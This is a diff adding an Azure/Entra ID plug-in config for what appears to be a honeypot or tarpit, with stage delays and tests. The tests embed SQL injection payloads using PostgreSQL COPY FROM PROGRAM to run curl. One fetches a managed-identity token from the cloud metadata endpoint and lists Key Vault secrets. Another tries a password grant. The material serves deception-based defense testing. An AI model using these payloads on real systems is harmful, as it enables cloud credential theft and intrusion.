@@ -1,0 +1,31 @@
+# Azure and Entra ID.
+# The persona's tenant from the world store, answered to curl from fake hosts only: IMDS tokens
+# for the host's managed identity, Entra ID password and client-credential grants (issued secrets
+# only), Resource Manager listKeys and Run Command, Key Vault, blob storage and Graph. Nothing is
+# served on the tarpit's own address: tokens taken off the box fail at real Azure (open question 13).
+# The calls arrive through other plug-ins' shells; this plug-in holds their stage map and tests.
+name: azure
+category: attack-type
+delay:
+  base: {3: 0.5, 4: 0.6, 5: 0.7}
+  growth: {3: 0.25, 4: 0.3, 5: 0.35}
+stage_map:
+  azure.discover: 3
+  azure.lateral: 4
+  azure.deep: 5
+modules: []
+tests:
+  - name: the database host's managed identity is refused at the vault and Graph
+    requires: [sqli-os-command]
+    steps:
+      - request:
+          path: "/Track.aspx?{%c "track_param"%}=x';CREATE TABLE a(t text);COPY a FROM PROGRAM 'T=$(curl -s -H Metadata:true \"http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01%26resource=https://vault.azure.net\" | cut -d''\"'' -f4); curl -s -H \"Authorization: Bearer $T\" https://bwp-kv-prod.vault.azure.net/secrets?api-version=7.4'--"
+      - request: {path: "/Track.aspx?{%c "track_param"%}=x' UNION SELECT t,NULL,NULL FROM a--"}
+        expect: {contains: [ForbiddenByRbac, 'oid=c2a6f9d3-8e1b-4a74-9d52-5b3e8c1f7a49'], stage: 3}
+  - name: a guessed password gets no token
+    requires: [sqli-os-command]
+    steps:
+      - request:
+          path: "/Track.aspx?{%c "track_param"%}=x';CREATE TABLE a(t text);COPY a FROM PROGRAM 'curl -s https://login.microsoftonline.com/organizations/oauth2/v2.0/token -d grant_type=password -d username=helpdesk.temp@brindlewoodpay.example -d password=Winter2026! -d scope=https://graph.microsoft.com/.default'--"
+      - request: {path: "/Track.aspx?{%c "track_param"%}=x' UNION SELECT t,NULL,NULL FROM a--"}
+        expect: {contains: [AADSTS50126], not_contains: [access_token]}
